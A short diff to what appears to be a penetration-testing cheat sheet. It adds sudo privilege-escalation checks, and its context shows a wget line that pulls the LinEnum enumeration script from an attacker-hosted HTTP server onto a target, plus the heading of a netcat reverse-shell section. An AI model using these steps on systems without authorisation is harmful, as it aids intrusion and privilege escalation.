@@ -3,6 +3,12 @@
 - [Lin Enum](https://github.com/rebootuser/LinEnum)
 - [Crypto Chef](https://gchq.github.io/CyberChef/)
 
+### Sudo basic escalation
+```
+sudo -l
+sudo -u theuser <app>
+```
+
 ### Quick Python HTTP server
 Will serve any file in directory
 ```shell
@@ -12,7 +18,6 @@ To fetch from the remote machine
 ```shell
 wget http://<ip>:8000/LinEnum.sh
 ```
-
 
 ### nc reverse shell
 Listener
